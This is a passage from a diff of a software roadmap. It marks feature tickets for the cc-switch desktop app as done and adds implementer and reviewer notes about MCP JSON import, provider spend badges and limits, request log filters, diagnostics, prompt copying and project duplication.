+- Implementer: Adds Database::get_unpriced_models plus a log_pricing_basis helper that applies the same rules as resolve_log_pricing (a test checks they agree; DB2-09 code is untouched), the get_unpriced_models command, useUnpricedModels under usageKeys.all, and an UnpricedModelsSection at the top of PricingConfigPanel whose Add price button reuses handleAddNew with {modelId: pricingId, displayName: model}. One deviation from the spec: groups are merged by normalized pricing id rather than by raw basis, so spellings like Case-Model, case-model and vendor/case-model:beta appear as one row named after the spelling with the most tokens, and the tokens column uses cache-normalized fresh input plus output, cache read and cache write.
+- Reviewer: The implementation is correct and complete. log_pricing_basis matches resolve_log_pricing, and a test checks that they agree. The pricing id is model_pricing_candidates(basis)[0], which is the same id the DB2-08 normalization saves, so a saved price matches. Bases that already have a price are dropped. The SQL row filter is the backfill filter plus the multiplier and 2xx rules. Merging spellings by normalized id is a sensible deviation, since one price covers all of them. The add-price prefill flows through handleAddNew into PricingEditModal with isNew set. The mutations already invalidate usageKeys.all. Both the Rust and vitest tests assert real behavior. Two small fixes: (1) the English title read '1 models used without pricing' when count was 1, so it now says 'model(s)', following the project's existing convention (no plural keys are used anywhere); (2) the cheap status, cost and usage predicates now come before the correlated session dedup subquery in the full-table GROUP BY scan.
+
 #### FTR2-10
 
 **Import several MCP servers at once by pasting an mcpServers JSON block**
 
 - Type: feature · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C31 (L8_fea) · Status: planned
+- Batch: C31 (L8_fea) · Status: done (review approved)
 - Files: `src-tauri/src/services/mcp.rs`, `src-tauri/src/deeplink/mcp.rs`, `src-tauri/src/commands/mcp.rs`, `src-tauri/src/lib.rs`, `src-tauri/tests/mcp_commands.rs`, `src/lib/api/mcp.ts`, `src/hooks/useMcp.ts`, `src/utils/mcpJsonImport.ts (new)`, `src/components/mcp/McpJsonImportDialog.tsx (new)`, `src/components/mcp/UnifiedMcpPanel.tsx`, `src/App.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/utils/mcpJsonImport.test.ts (new)`, `tests/components/McpJsonImportDialog.test.tsx (new)`
 
 **Problem.** MCP servers are almost always published as an `{"mcpServers": {...}}` block (README snippets, Claude Desktop / Cursor configs). The add form accepts exactly one server and explicitly rejects that shape: src/components/mcp/useMcpValidation.ts:71-72 returns `mcp.error.singleServerObjectRequired` when the JSON has an `mcpServers` key, and parseSmartMcpJson only unwraps a single-key object (src/utils/formatters.ts:43-57). Batch import from such a block already exists in the backend but is reachable only through a deep link (src-tauri/src/deeplink/mcp.rs:39-150, base64 config + apps param). That path also upserts each spec without `crate::mcp::validation::validate_server_spec` (deeplink/mcp.rs:98-142; validator at src-tauri/src/mcp/validation.rs:8), so a malformed entry is saved and synced to live configs. 'Import existing' (commands/mcp.rs:53) only reads the apps' own config files.
@@ -2314,12 +2835,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise, consistent facts (useMcpValidation.ts:71-72 rejects mcpServers blocks; parseSmartMcpJson unwraps one key only; batch import exists only behind deep links at deeplink/mcp.rs:39-150 and upsert_server does not validate). Verified symbols at HEAD: McpImportResult/McpImportError (deeplink/mcp.rs:17/29), pub(crate) parse_mcp_apps (:154), validate_server_spec (mcp/validation.rs:8), UnifiedMcpPanel useImperativeHandle (:116), App.tsx mcp.importExisting (:1441). Took the design proposal (validate only NEW entries, size/count limits, pure TS detector for the preview + its test, plain Textarea, default target Claude, `content` param) plus the evidence lens's order-independence note with CFG2-04. High value: mcpServers blocks are how MCP configs are published.
 
+**Implementation outcome.** done (review approved) — batch C31; commits 872cab7.
+
+- Implementer: Moved McpImportResult/McpImportError and the batch loop into McpService::import_servers_from_map, which now validates NEW specs (the deep-link import uses it too). Added parse_mcp_servers_json and import_from_json_text (accepts an mcpServers block, a bare map or "id": {...} fragments with an optional trailing comma; limits 256 KiB / 100 servers), the import_mcp_servers_from_json command (spawn_blocking), mcpApi.importFromJson, useImportMcpFromJson, the detectMcpServerIds util, McpJsonImportDialog (opened through openJsonImport) and a 'Paste JSON' header button; only McpImportResult is re-exported from deeplink::mcp, because a re-export of McpImportError was unused and failed clippy.
+- Reviewer: No defects found. The batch loop is now McpService::import_servers_from_map, and the deep link calls it. Existing ids keep their spec and only gain the new app flags. New ids go through validate_server_spec, and empty ids are rejected. parse_mcp_servers_json accepts an mcpServers block, a bare map and fragments (with a trailing comma), and enforces the 256 KiB and 100-server limits. The TS detectMcpServerIds handles the same shapes as the Rust parser. The command is registered and the wrapper, hook (onSettled invalidates ['mcp','all']), dialog, imperative handle, App button, MSW handler and all 4 locales are in place. The Rust tests (mcp_commands x5, services::mcp unit tests, deeplink failed-entry test) and the vitest tests assert real behaviour. Behaviour change, as the spec allows: a URL-only spec without a 'type' now fails validate_server_spec and lands in `failed`, for both paste and deep link. Such specs were already broken in the live configs, because Codex and Claude would write them as stdio with no command.
+
 #### FTR2-01
 
 **Show each provider's spend today / this month on provider cards (one batched query) and replace the dead check_provider_limits command**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C15 (L4_usage) · Status: planned
+- Batch: C15 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/database/dao/usage_rollup.rs`, `src-tauri/src/services/usage_stats.rs`, `src-tauri/src/services/mod.rs`, `src-tauri/src/commands/usage.rs`, `src-tauri/src/lib.rs`, `src/types/usage.ts`, `src/lib/api/usage.ts`, `src/lib/query/usage.ts`, `src/components/providers/ProviderSpendBadge.tsx (new)`, `src/components/providers/ProviderList.tsx`, `src/components/providers/ProviderCard.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/ProviderSpendBadge.test.tsx (new)`, `tests/components/ProviderList.test.tsx`
 
 **Problem.** A per-provider spend/limit feature is half built and invisible. Provider meta already has `limitDailyUsd` / `limitMonthlyUsd` (src-tauri/src/provider.rs:436-441; the legacy providers.limit_daily_usd/limit_monthly_usd columns added at database/schema.rs:604-605 are unused), `Database::check_provider_limits` computes today/month cost per provider (src-tauri/src/services/usage_stats.rs:1698-1786, struct ProviderLimitStatus at :1790), it is registered as a command (commands/usage.rs:286, lib.rs:1483) and wrapped as `usageApi.checkProviderLimits` (src/lib/api/usage.ts:179) - but nothing in src/ calls it, so users cannot see what a provider has cost today or this month without opening the usage dashboard and filtering. The existing function is also unfit for a list view: it is one provider per call (N IPC calls + 2N aggregates for N cards) and filters with `date(datetime(created_at,'unixepoch','localtime')) = date('now','localtime')` (:1737) and a strftime month match (:1756), which cannot use idx_request_logs_created_at. (Note: session-import rows use placeholder provider ids such as '_session' / '_codex_session' (session_usage.rs:637, session_usage_codex.rs:677), so they never match a real provider id - there is no double counting to fix here.) ProviderCard today only shows the remote usage-script footer (UsageFooter), not local spend.
@@ -2343,12 +2869,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise; both refute the candidate's 'session-log rows are double counted' claim (session imports use placeholder provider ids '_session'/'_codex_session'/..., verified session_usage.rs:637, session_usage_codex.rs:677), so the effective_usage_log_filter is dropped in favour of an inner join on providers. Adopted the design lens's split (original ~600+ lines): this ticket = batched overview query + card badge; limit inputs -> FTR2-R1; routing -> FTR2-02. Lenses disagreed on check_provider_limits (evidence: re-implement on top; design: delete). Decided DELETE after checking HEAD: its only reference is the uncalled wrapper usageApi.checkProviderLimits (src/lib/api/usage.ts:179) and TS type (src/types/usage.ts:139); the overview supersedes it and QA2-02's registered->invoked guard would otherwise need an exception. Added the defensive `date < today` rollup bound and the legacy-column note from the evidence lens.
 
+**Implementation outcome.** done (review added fixes) — batch C15; commits b25fe69; review fixes c379a1a.
+
+- Implementer: Added the batched get_provider_spend_overview. It runs three exact-app_type queries with an inner join on providers. It reuses the new local_midnight_ts, which is split out of compute_local_midnight_cutoff. It feeds ProviderSpendBadge on the cards of claude, claude-desktop, codex, gemini and grokbuild, and ProviderList calls useProviderSpendOverview once per render. check_provider_limits, its command, both ProviderLimitStatus types and usageApi.checkProviderLimits are deleted. Deviations: limits are formatted with 6 decimals like the usage amounts, and 'exceeded' is compared at 6-decimal precision so rounding in float sums cannot hide a limit that was just reached. The exceeded colour is red-500/600 (as in ProviderHealthBadge) rather than the destructive token, which is hard to read in dark mode.
+- Reviewer: No functional defects. Every acceptance criterion holds. - get_provider_spend_overview runs three queries with exact app_type matching. The detail and rollup queries inner-join providers, which drops the _session placeholders and deleted providers. - Rows before local midnight count toward the month only. Rows before the 1st of the month and last month's rollups are excluded, and a defensive date < today bound guards the rollup query. - Limit parsing ignores '', 'abc', '0', '-1', inf and NaN. A provider with only a limit is returned with zero usage. - check_provider_limits, both ProviderLimitStatus types and usageApi.checkProviderLimits are gone. Only the roadmap docs still mention them. - ProviderList calls the hook once, enabled only for SPEND_APPS. The badge levels (plain, warning, exceeded) and the title are tested. - compute_local_midnight_cutoff behaves as before. - The spend and local_midnight tests also pass under TZ=America/Santiago, America/Los_Angeles (DST starts between the 1st and the test's 'now'), Asia/Kolkata and Pacific/Auckland. - The implementer's deviations are reasonable: limits shown with 6 decimals, 'exceeded' compared at 6-decimal precision, and red-500/600 as in ProviderHealthBadge.  One nit fixed: a test doc comment claimed the local_midnight_ts invariant holds 'in every time zone'. That is false for a zone that skipped a whole day (Pacific/Apia, 2011-12-30), so the comment now says which zones it covers.
+
 #### FTR2-R1
 
 **Let users set daily/monthly spend limits per provider in the provider form (Claude, Codex, Gemini)**
 
 - Type: feature · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: absent (evidence check done by reconciler: accept), design lens: accept)
-- Batch: C37 (final) · Status: planned
+- Batch: C37 (final) · Status: done (review added fixes)
 - Files: `src/types.ts`, `src/components/providers/forms/ProviderAdvancedConfig.tsx`, `src/components/providers/forms/ProviderForm.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/ProviderAdvancedConfig.test.tsx (new)`, `tests/components/ProviderForm.submit.test.tsx`, `src/components/providers/forms/helpers/providerMeta.ts (only if FEP2-09 landed first)`, `tests/components/providerMeta.test.ts (only if FEP2-09 landed first)`
 - Depends on: FTR2-01
 
@@ -2371,12 +2902,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** New ticket from the design lens, split out of FTR2-01 (form half); the evidence lens had no separate entry, so I did its check at HEAD: pricingConfig state (ProviderForm.tsx:281-292) and its reset effect (:316-325), costMultiplier isNonNegativeDecimalString validation (:1043-1047), nextMeta spreads baseMeta (:1392-1399) and writes costMultiplier/pricingModelSource (:1451-1457), single ProviderAdvancedConfig render site excluding opencode/openclaw/hermes/omo (:2421-2429), props pricingConfig/onPricingConfigChange only (ProviderAdvancedConfig.tsx:23-26), no limitDailyUsd/limitMonthlyUsd in src/types.ts. All correct. Added the FEP2-09 (buildProviderMeta extraction) ordering note. User-visible only together with FTR2-01.
 
+**Implementation outcome.** done (review added fixes) — batch C37; commits 005b4d5; review fixes 9205a9f.
+
+- Implementer: Added limitDailyUsd/limitMonthlyUsd to the TS ProviderMeta. Added an optional collapsible spend-limits section to ProviderAdvancedConfig (Wallet icon, two text inputs with inputMode=decimal, starts open when a value is set). Wired state, reset, validation and nextMeta into ProviderForm; values are saved trimmed and an emptied field drops its key. Two deviations from the spec: (1) the render condition is factored into a `showAdvancedConfig` const, and validation only runs when the section is shown, so OpenCode/OpenClaw/Hermes forms are unchanged and keep any stored values as they are; (2) inputs are type=text rather than number so that invalid input like 'abc' reaches the validator. The hint also says 'Leave empty for no limit'.
+- Reviewer: The implementation is correct and meets every acceptance criterion. The ProviderMeta type has limitDailyUsd/limitMonthlyUsd. ProviderAdvancedConfig has an optional collapsible section (Wallet icon, inputMode=decimal, starts open when a value is set). ProviderForm has the state, the reset effect, the isNonNegativeDecimalString validation that blocks submit with a toast, and the trimmed nextMeta values; an emptied field writes undefined, so the key is dropped. All other meta is preserved through the baseMeta spread. The keys are translated in all 4 locales. Claude Desktop and Grok Build go to other form components, and OpenCode, OpenClaw and Hermes stay unchanged behind showAdvancedConfig. The implementer's deviations are sound: type=text so that 'abc' reaches the validator, and validation only runs when the section is visible. The tests assert real behavior; toast.error is cleared between tests by setupTests clearAllMocks.  I found and fixed one defect. FTR2-01's card spend badge reads the limits from the provider-spend overview query (usageKeys.providerSpend(appId), staleTime 30s, refetch 60s), and useAddProviderMutation and useUpdateProviderMutation did not invalidate it. A limit that was just set or cleared therefore only appeared on the card after up to 60s. Both mutations now invalidate it, and a test was added for each. I confirmed both tests fail without the fix.  One minor point I left as is: for opencode/openclaw/hermes, nextMeta re-writes any stored limit values trimmed. This has no practical effect.
+
 #### FTR2-09
 
 **Request log: filter by status class (errors only, 4xx, 5xx) and search model / error text**
 
 - Type: feature · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C15 (L4_usage) · Status: planned
+- Batch: C15 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`, `src/types/usage.ts`, `src/components/usage/RequestLogTable.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/RequestLogTable.test.tsx`
 
 **Problem.** When something goes wrong users open the request log to find failures, but the only log-specific filter is an exact status-code select with five hard-coded values (src/components/usage/RequestLogTable.tsx:185-206: all/200/400/401/429/500). Failures with 403, 404, 408, 502, 503, 504, 529 or network errors cannot be selected at all, there is no 'all errors' view, and there is no way to search the log for a model name, request id or error message. The backend filter mirrors this: LogFilters has only `status_code: Option<u16>` (src-tauri/src/services/usage_stats.rs:154-161) applied as `l.status_code = ?` (:1592-1595). The new CSV export (FEA-18) reuses the same filters, so 'export only failed requests' is impossible too.
@@ -2398,12 +2934,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise with matching facts (hard-coded codes at RequestLogTable.tsx:185-206, LogFilters only status_code at usage_stats.rs:154-161, equality filter at :1592-1595, CSV export reuses effectiveFilters). Took the design proposal (single select value space mapped to statusClass XOR statusCode, inline 300 ms debounce since useDebouncedValue no longer exists - grep confirms, no LOWER because SQLite LIKE is ASCII case-insensitive) and vi.mock-based tests (both lenses agree the component test mocks query/api modules). Corrected a defect in the design SQL: get_request_logs uses anonymous `?` placeholders, so the search pattern must be bound four times rather than as `?1`. Function-level overlap with DB2-02.
 
+**Implementation outcome.** done (review added fixes) — batch C15; commits ccbcde7; review fixes 719585c.
+
+- Implementer: LogFilters gains statusClass and search. statusClass only accepts the four allowed classes; anything else returns InvalidInput. search is trimmed, at most 200 characters, a LIKE-escaped substring, and its pattern is bound four times to the anonymous '?' placeholders. RequestLogTable gets one combined status select (statusClass XOR statusCode) and a search box with a 300 ms debounce. Both reset the page, and the CSV export uses both. I also added statusClass and search to the useRequestLogs query key (src/lib/query/usage.ts, not in the ticket's file list); without that the filters would not refetch. The LIKE escaping is now a shared escape_like helper, reused by query_model_pricing_prefix.
+- Reviewer: Backend: - The status_class allowlist rejects unknown values with InvalidInput. - The search term is trimmed, capped at 200 chars and LIKE-escaped with ESCAPE '\'. The pattern is bound 4 times to anonymous placeholders, in the right order. - The count and page queries apply the same conditions. - The rows the acceptance criteria name ('Errors (all)' showing 403/404/502/529 and network-0, plus '50%' and 'a_b' matched literally) are covered by tests in usage_stats.rs and in the DB2-01 matrix.  Frontend: - The status select maps to statusClass XOR statusCode. - The search has a 300 ms debounce. Both filters reset the page, the CSV export passes both, and the query key includes both.  One UI defect fixed: the status SelectTrigger was a fixed 150px with whitespace-nowrap. The Japanese label 'クライアントエラー (4xx)' (about 178px with padding and the chevron) spilled over the search box. The trigger now grows from a 150px minimum.  Minor, not fixed: clicking Export within 300 ms of typing exports with the previous (debounced) search term, which is the same term the table is still showing.
+
 #### FTR2-05
 
 **Let provider deep links without an API key be completed in the import dialog**
 
 - Type: feature · Priority: P2 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: accept)
-- Batch: C27 (L7_fep) · Status: planned
+- Batch: C27 (L7_fep) · Status: done (review approved)
 - Files: `src/components/DeepLinkImportDialog.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/components/DeepLinkImportDialog.test.tsx`
 
 **Problem.** The deep-link docs list `apiKey` as optional (docs/user-manual/en/5-faq/5.3-deeplink.md:50 `| apiKey | No | API key |`), and sharing a provider without its secret is the safe way to share a team setup. But import_provider_from_deeplink rejects such links: src-tauri/src/deeplink/provider.rs:44-52 `merged_request.api_key.as_ref().ok_or_else(|| ... "API key is required (either in URL or config file)")` and `if api_key.is_empty() { Err("API key cannot be empty") }`. The import dialog gives the user no way to supply one: it only renders a masked read-only value (`maskedApiKey` falls back to "****", src/components/DeepLinkImportDialog.tsx:244-247, shown at :446-455) and handleImport sends the request unchanged (:128-134), so the user sees the confirmation screen, presses Import and gets an error.
@@ -2423,12 +2964,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses accept with identical facts (docs mark apiKey optional at 5.3-deeplink.md:50; backend rejects missing/empty keys at deeplink/provider.rs:44-52; dialog shows only a mask and imports unchanged; merge helpers fill api_key only when empty, so a typed key wins). Used the design lens's precise proposal (trim-based needsApiKey - the mask also shows '****' for short keys -, reset on request change, show/hide labels) and its emitTauriEvent-based tests; added the FEP2-04 overlap note. Priority P2 (closes a documented-but-broken path; prerequisite for keyless sharing in FTR2-06). Frontend-only, small.
 
+**Implementation outcome.** done (review approved) — batch C27; commits 8439ef1.
+
+- Implementer: When a provider request (resource provider or legacy missing) has no key or a blank one, DeepLinkImportDialog shows a password input with an Eye/EyeOff toggle and a hint. Import stays disabled until a non-blank key is typed, and the trimmed key is sent in request.apiKey; the typed key and the visibility toggle reset when the request changes or the dialog opens or closes. I also added one sentence to the apiKey row of docs/user-manual/{en,zh,ja}/5-faq/5.3-deeplink.md (the ticket marked this optional).
+- Reviewer: No defects found. I checked the following. needsApiKey is trim-based and computed from the merged request. The typed key wins on the backend: parse_and_merge_config fills api_key only when it is empty, and build_*_settings use request.api_key. The reset effect on [request, isOpen] clears the key and the visibility toggle when another link arrives or the dialog closes, and keeps them on an import error. Import is disabled until a non-blank key is typed. The input is type=password with autoComplete=off. Tests cover a keyless link, a blank key, a keyed link, an MCP link and the reset. The docs sentence (optional in the ticket) was added for en/zh/ja.
+
 #### FTR2-13
 
 **Add 'Open log folder' and 'Copy diagnostics' (redacted) to Settings for bug reports**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C31 (L8_fea) · Status: planned
+- Batch: C31 (L8_fea) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/diagnostics.rs (new)`, `src-tauri/src/services/mod.rs`, `src-tauri/src/commands/config.rs`, `src-tauri/src/commands/settings.rs`, `src-tauri/src/lib.rs`, `src/lib/api/settings.ts`, `src/components/settings/LogConfigPanel.tsx`, `src/components/settings/DiagnosticsDialog.tsx (new)`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/LogConfigPanel.test.tsx (new)`
 
 **Problem.** The app writes its log to <app_config_dir>/logs/cc-switch.log (panic_hook::get_log_dir, src-tauri/src/panic_hook.rs:42-44; plugin target configured at src-tauri/src/lib.rs:410-428) and crash reports to crash.log, but the Log settings panel only offers an enable switch and a level select (src/components/settings/LogConfigPanel.tsx:47-80) - there is no command to open the log folder (the only folder openers are open_config_folder / open_app_config_folder, src-tauri/src/commands/config.rs:165-242) and no way to collect the environment details maintainers ask for in issues (app version, OS, enabled apps, proxy/takeover state, directory overrides). Users paste screenshots or, worse, raw config files that contain API keys.
@@ -2449,12 +2995,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Both lenses revise; facts agree (get_log_dir at panic_hook.rs:42-44, LogConfigPanel only has enable/level, no open-log-folder command, no diagnostics report). Small disagreement on the upstream proxy: evidence lens would print scheme://host:port, design lens only 'configured yes/no' - took the design (safer: the URL can carry credentials, the known phase-1 follow-up) together with its preview dialog before copying (provider names can be personal), pure endpoint_host/tilde_home helpers with table tests and the existing copyText helper. Good maintainer value for bug reports.
 
+**Implementation outcome.** done (review added fixes) — batch C31; commits df9dd35; review fixes eed5056.
+
+- Implementer: New services/diagnostics.rs: an allowlisted DiagnosticsInput, the pure build_diagnostics_report, the endpoint_host and tilde_home helpers (tilde_home also masks the home path when it appears in the middle of a path), and summarize_app/dir_overrides; collect_diagnostics takes a ProxyRuntime (running state and port, read asynchronously from ProxyService::get_status) as an extra argument. Added the open_log_folder and get_diagnostics_report commands with their settingsApi wrappers, plus a DiagnosticsDialog (read-only preview, copyText, success toast) opened from new buttons in LogConfigPanel.
+- Reviewer: One bug, fixed. collect_diagnostics fell back to the database is_current flag even for additive-mode apps (OpenCode, OpenClaw, Hermes). These apps have no current provider (ProviderService::current returns an empty id), so a stale flag appeared in the report as their Current provider and endpoint. The fix adds a current_provider_id helper that skips these apps and extends the smoke test; I confirmed the new assertion fails without the fix. Everything else checks out: redaction uses an allowlisted DiagnosticsInput; endpoint_host drops userinfo, path, query and fragment; tilde_home also masks the home path in the middle of a path; sync and the upstream proxy are reduced to booleans; the leak test covers the API key, WebDAV and S3 secrets, the proxy URL and the home path. open_log_folder uses panic_hook::get_log_dir and creates the folder if it is missing. get_diagnostics_report reads the proxy status asynchronously and then runs spawn_blocking. The dialog has a read-only preview, copyText and a toast. Locales and MSW handlers are present.
+
 #### FTR2-07
 
 **Copy a prompt to other apps (CLAUDE.md -> AGENTS.md / GEMINI.md) from the Prompts panel**
 
 - Type: feature · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C27 (L7_fep) · Status: planned
+- Batch: C27 (L7_fep) · Status: done (review approved)
 - Files: `src/lib/promptCopy.ts (new)`, `src/components/prompts/CopyPromptDialog.tsx (new)`, `src/components/prompts/PromptListItem.tsx`, `src/components/prompts/PromptPanel.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/lib/promptCopy.test.ts (new)`, `tests/components/CopyPromptDialog.test.tsx (new)`
 
 **Problem.** Prompts are stored per app and written to each tool's own file (src-tauri/src/prompt_files.rs:12-37: CLAUDE.md for Claude, AGENTS.md for Codex/Grok/OpenCode/OpenClaw/Hermes, GEMINI.md for Gemini), so users who run several CLIs keep the same instructions in several places. The Prompts panel only offers toggle/edit/delete per item (src/components/prompts/PromptListItem.tsx:47-70) and the API has no cross-app operation (src/lib/api/prompts.ts:14-38: get/upsert/delete/enable/import/getCurrentFileContent). Reusing a prompt in another app currently means switching app, opening Add, and pasting the content by hand.
@@ -2474,12 +3025,17 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 
 **Review notes.** Evidence lens accepted the backend-command design but itself noted that a frontend-only variant over upsert_prompt is equally safe; design lens rewrote it frontend-only. Verified at HEAD: PromptService::upsert_prompt (services/prompt.rs:90-107) early-returns to db.save_prompt for a new disabled prompt without touching the live file, and prompts are keyed by (id, app_type) (database/schema.rs:78-82) - so no new command, lib.rs registration, MSW handler or Rust test is needed. Adopted the design version (pure planPromptCopy + copyPromptToApps in src/lib/promptCopy.ts, tests/lib exists). Claude Desktop must stay excluded (prompt_file_path errors for it).
 
+**Implementation outcome.** done (review approved) — batch C27; commits dc07159.
+
+- Implementer: New src/lib/promptCopy.ts (PROMPT_APPS, getPromptCopyTargets, planPromptCopy, copyPromptToApps, summarizePromptCopy), a new CopyPromptDialog, a Copy button on PromptListItem, and dialog state in PromptPanel; there is no new command. Differences from the ticket: prompts have no react-query cache, so instead of invalidating a query the dialog fires the existing 'prompt-imported' window event for each target that got a new prompt. I also added one key, prompts.copyToNoTargets, for the case where no other app is visible.
+- Reviewer: No defects found. I checked the following. PromptService::upsert_prompt at base 64554ca saves a new disabled prompt with save_prompt only and never touches the live file. The prompts table is keyed by (id, app_type), so reusing the same id across apps is safe. Every app in PROMPT_APPS has a prompt file and a Prompts view in App.tsx, and Claude Desktop is excluded. Every upsert has enabled=false. Copying again reports the target as already present when the trimmed content matches. A failure for one target is recorded and the remaining targets still run (Tauri errors are strings, so String(error) is fine). The 'prompt-imported' event replaces query invalidation; this is a reasonable deviation, since prompts have no react-query cache and PromptPanel already listens for this event. The i18n keys apps.*, common.copy and prompts.copyTo* exist in all 4 locales. No new Tauri command.
+
 #### FTR2-08
 
 **Projects: show what each project contains (with missing items) and allow duplicating a project**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C32 (L8_fea) · Status: planned
+- Batch: C32 (L8_fea) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/services/profile.rs`, `src-tauri/src/commands/profile.rs`, `src-tauri/src/lib.rs`, `src-tauri/tests/profile_roundtrip.rs`, `src/lib/api/profiles.ts`, `src/lib/query/profiles.ts`, `src/components/profiles/ProfileManageDialog.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/ProfileManageDialog.test.tsx (new)`
 
 **Problem.** Project profiles (headline feature of 3.17.0) are opaque: ProfileManageDialog lists only names with rename/delete buttons (src/components/profiles/ProfileManageDialog.tsx:95-160) and its doc comment states snapshots are maintained only by auto-save (:31-36). The payload holds provider id, MCP ids, skill ids and prompt id per app (src-tauri/src/services/profile.rs:122-133) and apply() silently skips ids that no longer exist ('dangling', plan_toggles at profile.rs:169-187), but the user cannot see what a project will switch to, whether a slot was ever captured (scope_captured, profile.rs:158-165), or that it references a deleted provider. There is also no way to start a new project from an existing one: commands are list/create/update/delete/clear/apply only (src-tauri/src/lib.rs:1355-1360), and create() always snapshots the *current* state (profile.rs:246-266).
@@ -2498,6 +3054,11 @@ Delete the create_backup tests (:920-1018); database/backup.rs has its own backu
 **Risks.** Read-only summary plus an additive insert; no schema change. SYN-15 backlog (profile apply: deactivate prompt for 'no prompt') edits apply() in services/profile.rs - this ticket adds new functions only. create_profile does not refresh the tray itself - the frontend mutation calls updateTrayMenuSafely (src/lib/query/profiles.ts:30-33); useDuplicateProfileMutation must do the same. SYN2-06 edits apply() in the same file (different function).
 
 **Review notes.** Evidence lens accepted, design lens revised; facts agree (ProfileManageDialog shows only names + rename/delete, payload/scope_captured/plan_toggles at services/profile.rs:122-187, create() snapshots current state, no duplicate/summary command). Took the design change: one get_profile_summaries call that loads providers/MCP/skills/prompts once for the whole dialog (instead of a per-row get_profile_summary that reloads every table per expand), PerApp slots claude/claude-desktop/codex (verified PerApp::get at profile.rs:98-105). Added the evidence lens's tray-refresh note.
+
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C32p; commits aea501a.
+
+- Implementer: Ported a4c4d5a with no conflicts. On the old base and on the current base, the profile service, command, dialog, API and query files are identical, so the old diff fits as-is. I re-checked every acceptance criterion and test-plan item on this tree: one get_profile_summaries call, missing provider/MCP/skill/prompt counts, and duplicate_profile, which copies the payload under a new id, leaves current-project pointers alone, refreshes the tray and rejects blank names and unknown ids. One deviation from the proposal: the summary line is built from separate keys (summaryApp/summaryMcp/summarySkills/summaryPrompt/summaryEmpty/promptDeleted) instead of a single profiles.summaryLine template, so that missing items can be shown in amber; the toast reuses profiles.createSuccess/createFailed.
+- Reviewer: No defects found, so nothing was fixed. The base is correct (64554ca is an ancestor of HEAD). All acceptance criteria are met. (1) One get_profile_summaries call loads providers and prompts once for each of claude, claude-desktop and codex, plus all MCP servers and all installed skills, then summarizes every profile. captured comes from the new app_captured helper; scope_captured now calls it and behaves exactly as before. (2) Missing items are found the same way apply() finds dangling ids: the provider and prompt are looked up by id in that app's table, and MCP/skill ids are checked against every row in the table. *_count counts only items that still exist and *_missing counts deleted ones; this is documented in both the Rust and TS types. A payload that fails to parse is summarized as not captured instead of failing the whole call. (3) duplicate trims the name and rejects a blank one, rejects an unknown id, copies the payload string as-is under a new uuid with sort_order None, and never touches the current-project pointers. The mutation invalidates ['profiles'] (the summaries key is ['profiles','summaries'], so it refreshes too) and calls updateTrayMenuSafely. The tray builds its menu from get_all_profiles, so the copy shows up there. (4) The UI shows one line per captured app, merges uncaptured apps into one 'not captured yet' line, shows missing items in amber, and puts the Copy button between rename and delete. The new row starts in inline rename, using the name the backend returns. i18n escapeValue is false, so names containing & are not escaped in the copy name. The query is enabled only while the dialog is open and staleTime is 0, so reopening the dialog refetches after providers, MCP servers, skills or prompts were deleted elsewhere. One accepted deviation from the proposal: the summary line is built from separate keys instead of a single profiles.summaryLine template, because missing items need amber styling. Every other key the spec names (notCaptured, providerDeleted, itemsMissing, duplicate, copyName) exists in all 4 locales with real translations. The tests assert real behavior: the Rust tests check a deleted provider, MCP server and skill, uncaptured slots, the camelCase JSON, an identical payload with a new id, all scope pointers unchanged, and that a blank name or unknown id is rejected and inserts nothing. The vitest file checks the amber classes and full line text, the duplicate_profile request body with the localized copy name, the inline rename of the copy, and that the tray is refreshed once. Minor cosmetic points left as they are: the en string '3 MCP (1 missing)' means 3 present 